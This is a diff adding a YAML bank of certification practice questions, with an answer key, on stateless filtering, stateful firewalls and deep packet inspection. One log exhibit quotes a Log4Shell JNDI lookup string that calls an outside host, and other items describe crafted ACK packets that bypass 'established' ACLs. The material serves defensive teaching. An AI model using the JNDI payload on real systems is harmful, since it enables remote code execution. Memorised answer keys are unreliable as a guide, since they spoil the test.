@@ -1,0 +1,580 @@
+certification: ccnacbr-200-201-v1.2
+topic: '4.3'
+questions:
+- id: ccnacbr-200-201-v1.2-4.3-q0001
+  difficulty: easy
+  type: single
+  question: Which device type decides on each packet independently, using only header fields such as addresses, protocol and ports?
+  choices:
+  - id: A
+    text: A stateful firewall that tracks every TCP connection in a table and checks replies against it
+    explanation: Incorrect. Stateful firewalls remember connections.
+  - id: B
+    text: A deep packet inspection engine
+    explanation: Incorrect. DPI inspects payload and application behaviour.
+  - id: C
+    text: A web application firewall
+    explanation: Incorrect. WAFs inspect HTTP content.
+  - id: D
+    text: A stateless packet filter
+    explanation: Correct. Stateless filters evaluate each packet against the rule list with no memory of earlier packets.
+  answer:
+  - D
+  explanation: Packet filtering = per-packet, header-only decisions (classic router ACLs).
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0002
+  difficulty: easy
+  type: single
+  question: What does a stateful firewall keep that a stateless packet filter does not?
+  choices:
+  - id: A
+    text: A connection (state) table of active sessions
+    explanation: Correct. The table lets it permit return traffic and reject packets that do not belong to a session.
+  - id: B
+    text: A copy of all application payloads for forensic replay
+    explanation: Incorrect. Stateful firewalls do not store payloads.
+  - id: C
+    text: A list of every URL users visit
+    explanation: Incorrect. URL logging is a proxy or DPI function.
+  - id: D
+    text: The antivirus signature database
+    explanation: Incorrect. AV signatures belong to file-scanning engines.
+  answer:
+  - A
+  explanation: State table entries track 5-tuple, TCP state, sequence windows and timeouts.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0003
+  difficulty: easy
+  type: single
+  question: Which capability is unique to deep packet inspection compared with stateful inspection?
+  choices:
+  - id: A
+    text: Tracking the TCP three-way handshake and sequence numbers for every session it forwards
+    explanation: Incorrect. Stateful firewalls already do this.
+  - id: B
+    text: Examining application-layer payload to identify protocols, content or threats
+    explanation: Correct. DPI looks inside the payload, beyond Layer 3 and 4 headers.
+  - id: C
+    text: Permitting traffic based on destination port
+    explanation: Incorrect. Packet filters can do this.
+  - id: D
+    text: Dropping packets from a specific source IP address
+    explanation: Incorrect. Any firewall can do this.
+  answer:
+  - B
+  explanation: DPI enables application identification, IPS signatures, URL and file inspection.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0004
+  difficulty: easy
+  type: single
+  question: A router ACL must permit replies from external web servers to inside clients. With a stateless ACL, what must the administrator configure?
+  choices:
+  - id: A
+    text: 'Nothing: stateless ACLs remember outbound connections and automatically let the replies back in'
+    explanation: Incorrect. Remembering connections is what stateless devices cannot do.
+  - id: B
+    text: A DPI signature for HTML
+    explanation: Incorrect. DPI is unrelated to basic return-traffic permission.
+  - id: C
+    text: A rule allowing inbound TCP from source port 80/443 to the clients' ephemeral ports
+    explanation: Correct. Stateless filters need explicit rules for return traffic, often with the 'established' keyword.
+  - id: D
+    text: A NAT pool for the web servers
+    explanation: Incorrect. NAT does not permit return traffic by itself.
+  answer:
+  - C
+  explanation: Stateless return rules are broad (any packet from port 443 to high ports), which attackers can exploit.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0005
+  difficulty: easy
+  type: single
+  question: Which inspection type typically has the highest processing cost per packet?
+  choices:
+  - id: A
+    text: Stateless packet filtering on the router's hardware path using simple header comparisons
+    explanation: Incorrect. Header-only checks are the cheapest.
+  - id: B
+    text: Stateful inspection
+    explanation: Incorrect. State lookups cost more than stateless checks but less than DPI.
+  - id: C
+    text: Routing table lookup
+    explanation: Incorrect. Routing lookups are not an inspection type and are highly optimised.
+  - id: D
+    text: Deep packet inspection
+    explanation: Correct. Parsing protocols, reassembling streams and matching signatures cost much more CPU than header checks.
+  answer:
+  - D
+  explanation: 'Cost rises: packet filter < stateful < DPI. Throughput figures with DPI/IPS enabled are usually much lower.'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0006
+  difficulty: easy
+  type: single
+  question: Which tool is an example of a basic stateless packet filter?
+  choices:
+  - id: A
+    text: A standard or extended ACL on a router interface
+    explanation: Correct. Classic IOS ACLs evaluate each packet's headers without session tracking.
+  - id: B
+    text: A next-generation firewall with application identification, URL filtering and IPS enabled
+    explanation: Incorrect. NGFWs perform stateful inspection and DPI.
+  - id: C
+    text: A reverse proxy with a web application firewall
+    explanation: Incorrect. A WAF inspects HTTP content.
+  - id: D
+    text: An inline IPS appliance
+    explanation: Incorrect. IPS appliances use DPI.
+  answer:
+  - A
+  explanation: ACLs are fast and simple but blind to sessions and content.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0007
+  difficulty: medium
+  type: single
+  question: Review the exhibit. Which statement about the two rule sets is correct?
+  exhibit: |
+    Set A (stateless)                           Set B (stateful)
+      tcp dport 443 accept   # outbound           ct state established,related accept
+      tcp sport 443 accept   # replies            ct state invalid drop
+      drop                                        tcp dport 443 ct state new accept
+                                                  drop
+  choices:
+  - id: A
+    text: Set A is more secure because it lists the ports explicitly in both directions of the web traffic
+    explanation: Incorrect. Listing both directions makes it broader, not safer.
+  - id: B
+    text: Set B drops unsolicited inbound packets with the ACK flag; set A lets them through
+    explanation: Correct. Set A's 'sport 443 accept' allows any packet from port 443; set B only accepts packets that belong to a tracked connection.
+  - id: C
+    text: Both sets behave identically for all traffic
+    explanation: Incorrect. They differ for packets not belonging to a connection.
+  - id: D
+    text: Set B blocks all return traffic from web servers
+    explanation: Incorrect. 'ct state established,related accept' allows the replies.
+  answer:
+  - B
+  explanation: Stateful rules accept replies only for connections the firewall saw start, defeating ACK scans and spoofed replies.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0008
+  difficulty: medium
+  type: single
+  question: An attacker sends TCP packets with only the ACK flag set to probe a network. How do a stateless filter with an 'established' rule and a stateful firewall differ?
+  choices:
+  - id: A
+    text: Both always drop ACK packets because they are invalid in TCP and never appear in real traffic
+    explanation: Incorrect. ACK packets are normal in established sessions.
+  - id: B
+    text: The stateful firewall passes them and the stateless filter drops them
+    explanation: Incorrect. The opposite is true.
+  - id: C
+    text: The stateless filter may pass them because 'established' only checks for ACK/RST; the stateful firewall drops them as not part of a session
+    explanation: Correct. 'established' is a flag test, not a session lookup.
+  - id: D
+    text: Both pass them because neither inspects TCP flags
+    explanation: Incorrect. Both can inspect flags; only the stateful one checks session membership.
+  answer:
+  - C
+  explanation: 'ACK scans map stateless filters: responses reveal which ports are filtered.'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0009
+  difficulty: medium
+  type: multiple
+  question: Which two functions require deep packet inspection rather than stateful inspection alone? (Choose two.)
+  choices:
+  - id: A
+    text: Blocking a specific file type downloaded over HTTP
+    explanation: Correct. File type detection requires reading payload (MIME type, magic bytes).
+  - id: B
+    text: Permitting reply traffic for outbound connections
+    explanation: Incorrect. Stateful inspection does this with the connection table.
+  - id: C
+    text: Detecting SQL injection strings in URL parameters
+    explanation: Correct. Matching content in the HTTP request requires payload inspection.
+  - id: D
+    text: Dropping TCP packets that arrive without a matching session
+    explanation: Incorrect. This is a state-table function.
+  - id: E
+    text: Enforcing TCP idle timeouts
+    explanation: Incorrect. Timeouts are a state-table function.
+  answer:
+  - A
+  - C
+  explanation: If the decision needs bytes beyond Layer 4 headers, it needs DPI.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0010
+  difficulty: medium
+  type: single
+  question: Why can DPI be ineffective against HTTPS traffic unless additional measures are taken?
+  choices:
+  - id: A
+    text: HTTPS uses UDP, which DPI engines cannot parse or reassemble in any way
+    explanation: Incorrect. HTTPS uses TCP (HTTP/3 uses QUIC over UDP); the issue is encryption.
+  - id: B
+    text: HTTPS packets are too small for inspection
+    explanation: Incorrect. Packet size is not the limitation.
+  - id: C
+    text: HTTPS bypasses all firewalls by design
+    explanation: Incorrect. HTTPS passes through firewalls subject to policy.
+  - id: D
+    text: The payload is encrypted, so content inspection needs TLS decryption
+    explanation: Correct. Without decryption, DPI sees only TLS metadata such as SNI and certificates.
+  answer:
+  - D
+  explanation: TLS decryption (forward proxy with internal CA, or reverse proxy with server keys) restores DPI visibility.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0011
+  difficulty: medium
+  type: single
+  question: What happens to established connections on a stateful firewall when its state table is full?
+  choices:
+  - id: A
+    text: Existing entries continue, but new connections may be dropped until entries expire
+    explanation: Correct. A full table prevents new sessions from being tracked and thus allowed.
+  - id: B
+    text: All existing connections are reset immediately so the table can be rebuilt from scratch
+    explanation: Incorrect. Firewalls do not reset all sessions when the table fills.
+  - id: C
+    text: The firewall switches to DPI mode
+    explanation: Incorrect. Table exhaustion does not change inspection mode.
+  - id: D
+    text: The firewall forwards all packets without checks
+    explanation: Incorrect. Fail-open behaviour on table exhaustion is not typical; denial of new sessions is.
+  answer:
+  - A
+  explanation: SYN floods target state tables; mitigations include SYN cookies, embryonic limits and timeouts.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0012
+  difficulty: medium
+  type: single
+  question: A stateful firewall permits outbound DNS queries. How does it handle the DNS response?
+  choices:
+  - id: A
+    text: It drops all UDP responses because UDP is connectionless and cannot be tracked in any way
+    explanation: Incorrect. Stateful firewalls track UDP flows by 5-tuple and timers.
+  - id: B
+    text: It permits the response if it matches a tracked UDP pseudo-session for that query
+    explanation: Correct. For UDP, the firewall creates a pseudo-session from the outbound packet and allows matching replies until a timeout.
+  - id: C
+    text: It requires an explicit inbound rule for UDP source port 53
+    explanation: Incorrect. That would be stateless behaviour.
+  - id: D
+    text: It forwards the response to a DPI engine that rewrites it
+    explanation: Incorrect. Rewriting is not standard handling.
+  answer:
+  - B
+  explanation: State for UDP and ICMP is approximated by address/port pairs and timeouts.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0013
+  difficulty: medium
+  type: single
+  question: Which attack is a stateless packet filter least able to stop compared with a stateful firewall?
+  choices:
+  - id: A
+    text: Traffic to a port that the ACL explicitly denies for every source and destination address
+    explanation: Incorrect. Both device types block explicitly denied ports.
+  - id: B
+    text: Traffic from a blocked source subnet
+    explanation: Incorrect. Both can block by source address.
+  - id: C
+    text: Spoofed packets crafted to look like replies, for example with ACK set from source port 80
+    explanation: Correct. Without a state table, a stateless filter cannot tell real replies from crafted ones.
+  - id: D
+    text: Packets to a destination network that is not routed
+    explanation: Incorrect. Routing decides that, not filter type.
+  answer:
+  - C
+  explanation: State tracking validates that a packet belongs to a legitimate conversation.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0014
+  difficulty: medium
+  type: single
+  question: An NGFW combines stateful inspection with DPI. In what order are these typically applied to a new connection?
+  choices:
+  - id: A
+    text: DPI first on every packet, including those the access policy would drop anyway
+    explanation: Incorrect. Inspecting traffic that will be denied wastes resources.
+  - id: B
+    text: DPI only after the connection has closed
+    explanation: Incorrect. Inline DPI acts during the session.
+  - id: C
+    text: Only DPI; stateful inspection is disabled on NGFWs
+    explanation: Incorrect. NGFWs keep stateful inspection as the base layer.
+  - id: D
+    text: State and access policy checks first, then DPI on the allowed traffic
+    explanation: Correct. Cheap checks filter out denied traffic before expensive content inspection.
+  answer:
+  - D
+  explanation: 'Layered processing improves performance: deny early, inspect what remains.'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0015
+  difficulty: medium
+  type: single
+  question: Which log entry most likely came from a DPI-capable device rather than a simple stateful firewall?
+  choices:
+  - id: A
+    text: '''Blocked: file type .exe in HTTP response from 198.51.100.4'''
+    explanation: Correct. Recognising a file type in an HTTP response requires payload inspection.
+  - id: B
+    text: '''Deny tcp 203.0.113.5/40000 -> 10.1.1.5/22 by ACL OUTSIDE_IN'' as logged by the interface access list'
+    explanation: Incorrect. That is a header-based decision.
+  - id: C
+    text: '''Teardown TCP connection 4411 duration 0:01:12 bytes 5520'''
+    explanation: Incorrect. Connection teardown is stateful logging.
+  - id: D
+    text: '''Deny TCP (no connection) flags ACK'''
+    explanation: Incorrect. This is a state-table decision.
+  answer:
+  - A
+  explanation: Content keywords (file type, URL, application, signature) indicate DPI.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0016
+  difficulty: medium
+  type: single
+  question: A company replaces a stateless router ACL with a stateful firewall at the Internet edge. Which change in security posture is most significant?
+  choices:
+  - id: A
+    text: All malware in HTTP downloads is now blocked automatically by the new device
+    explanation: Incorrect. Stateful inspection alone does not read payloads.
+  - id: B
+    text: Unsolicited inbound packets that pretend to be replies are now dropped
+    explanation: Correct. State tracking removes the need for broad 'reply' rules.
+  - id: C
+    text: Encrypted traffic can now be read
+    explanation: Incorrect. Stateful firewalls do not decrypt.
+  - id: D
+    text: Users are now authenticated before browsing
+    explanation: Incorrect. User authentication is a different feature.
+  answer:
+  - B
+  explanation: Stateful inspection is the baseline for modern perimeter security; DPI adds content awareness on top.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0017
+  difficulty: hard
+  type: single
+  question: Review the exhibit. A stateless ACL protects a server segment. Why does the attacker's packet pass?
+  exhibit: |
+    ip access-list extended OUTSIDE_IN
+     permit tcp any 10.95.0.0 0.0.255.255 established
+     permit tcp any host 10.95.1.10 eq 443
+     deny   ip any any log
+    interface Gi0/0
+     ip access-group OUTSIDE_IN in
+
+    Attacker packet: 203.0.113.66:80 -> 10.95.4.20:3389  flags=ACK
+  choices:
+  - id: A
+    text: The ACL is applied outbound, so it never sees inbound packets from the Internet at all
+    explanation: Incorrect. The ACL is applied inbound on the outside interface.
+  - id: B
+    text: ACLs cannot filter TCP flags
+    explanation: Incorrect. Extended ACLs can test TCP flags, which is what 'established' does.
+  - id: C
+    text: The 'established' keyword only checks that ACK or RST is set, so a crafted ACK packet matches
+    explanation: Correct. Stateless 'established' rules do not verify a real session exists.
+  - id: D
+    text: The source address is private and therefore always permitted
+    explanation: Incorrect. 203.0.113.66 is a documentation (public-range) address, and private addresses are not implicitly permitted.
+  answer:
+  - C
+  explanation: Stateful firewalls compare the packet to the state table, so a crafted ACK without a matching session is dropped.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0018
+  difficulty: hard
+  type: single
+  question: Attackers fragment an exploit into tiny IP fragments so that the TCP header and the malicious payload are split. Which statement about the three inspection types is most accurate?
+  choices:
+  - id: A
+    text: A stateless filter detects it best because fragments always carry a complete copy of every header field
+    explanation: Incorrect. Non-first fragments do not carry the TCP header.
+  - id: B
+    text: A stateful firewall decrypts fragments to inspect them
+    explanation: Incorrect. Fragmentation is not encryption.
+  - id: C
+    text: None of the three can process fragmented traffic at all
+    explanation: Incorrect. Firewalls and IPS engines routinely reassemble fragments.
+  - id: D
+    text: A DPI engine that reassembles fragments and streams can detect it; header-only filters may miss it
+    explanation: Correct. Reassembly restores the full payload and header for inspection.
+  answer:
+  - D
+  explanation: Fragmentation and segmentation evasion are countered by normalisation and reassembly before inspection.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0019
+  difficulty: hard
+  type: multiple
+  question: Which two statements correctly compare stateful inspection and DPI with respect to application protocols on non-standard ports? (Choose two.)
+  choices:
+  - id: A
+    text: A stateful firewall blocks SSH on TCP 443 because it tracks the TCP handshake
+    explanation: Incorrect. Handshake tracking is protocol-agnostic above TCP.
+  - id: B
+    text: A stateful firewall permits SSH on TCP 443 if the rule allows TCP 443
+    explanation: Correct. Stateful rules trust the port; they do not verify which protocol uses it.
+  - id: C
+    text: DPI only works on standard ports
+    explanation: Incorrect. Port-independent identification is a key DPI feature.
+  - id: D
+    text: DPI can identify SSH on TCP 443 and apply an application-based policy
+    explanation: Correct. Application identification recognises the protocol from its behaviour.
+  - id: E
+    text: Both technologies decrypt SSH
+    explanation: Incorrect. Neither normally decrypts SSH.
+  answer:
+  - B
+  - D
+  explanation: Port-based policy can be bypassed by tunnelling; DPI closes that gap.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0020
+  difficulty: hard
+  type: single
+  question: A team enables full DPI, IPS and file inspection on a firewall rated at 10 Gbps for stateful throughput. Latency rises and throughput drops to about 2.5 Gbps. What is the most accurate explanation?
+  choices:
+  - id: A
+    text: DPI features require far more processing per packet than stateful inspection, reducing throughput
+    explanation: Correct. Vendor datasheets typically show much lower 'threat protection' throughput than 'firewall' throughput.
+  - id: B
+    text: The firewall has a hardware fault that only appears when DPI is enabled and should be replaced immediately
+    explanation: Incorrect. Lower throughput with DPI is expected behaviour.
+  - id: C
+    text: Stateful inspection is disabled when DPI is enabled
+    explanation: Incorrect. DPI is added on top of stateful inspection.
+  - id: D
+    text: DPI only inspects the first packet of each flow
+    explanation: Incorrect. DPI inspects many packets of each flow, which is why it is costly.
+  answer:
+  - A
+  explanation: Size devices on the throughput with the inspection features you intend to enable.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0021
+  difficulty: hard
+  type: single
+  question: Review the exhibit. Which device type produced each log line?
+  exhibit: |
+    1  %SEC-6-IPACCESSLOGP: list EDGE_IN denied tcp 203.0.113.9(51000) -> 10.95.1.10(23), 1 packet
+    2  Deny TCP (no connection) from 203.0.113.9/80 to 10.95.4.20/51515 flags SYN ACK on interface outside
+    3  Drop: signature "LAB Log4Shell JNDI lookup in header" matched ${jndi:ldap://198.51.100.7/a} in User-Agent
+  choices:
+  - id: A
+    text: 1 DPI/IPS engine; 2 stateless ACL; 3 stateful firewall that tracked the HTTP session state
+    explanation: Incorrect. Line 3 references payload content, which needs DPI.
+  - id: B
+    text: 1 stateless ACL; 2 stateful firewall; 3 DPI/IPS engine
+    explanation: Correct. Line 1 is a header-only ACL match, line 2 is a state-table drop, line 3 matches payload content.
+  - id: C
+    text: All three came from a stateless ACL
+    explanation: Incorrect. Lines 2 and 3 need session state and payload inspection.
+  - id: D
+    text: 1 stateful firewall; 2 DPI/IPS engine; 3 stateless ACL
+    explanation: Incorrect. Line 3's content match cannot come from a stateless ACL.
+  answer:
+  - B
+  explanation: 'Recognise the decision basis: header fields (ACL), session membership (stateful), content (DPI).'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
+- id: ccnacbr-200-201-v1.2-4.3-q0022
+  difficulty: hard
+  type: single
+  question: Which situation shows a limitation shared by stateless filtering, stateful inspection and DPI without TLS decryption?
+  choices:
+  - id: A
+    text: A packet to a denied port from an external address that the policy explicitly blocks
+    explanation: Incorrect. All three can block it by header.
+  - id: B
+    text: Replies to a legitimate outbound session
+    explanation: Incorrect. Stateful and DPI devices handle these correctly.
+  - id: C
+    text: Malware delivered inside an HTTPS session to an allowed website
+    explanation: Correct. None of them can read encrypted content without decryption.
+  - id: D
+    text: An exploit in clear-text HTTP
+    explanation: Incorrect. DPI can detect it.
+  answer:
+  - C
+  explanation: Encryption pushes content inspection to decryption points or to endpoints.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://csrc.nist.gov/pubs/sp/800/41/r1/final
+  - https://www.rfc-editor.org/rfc/rfc9293
+  source: original
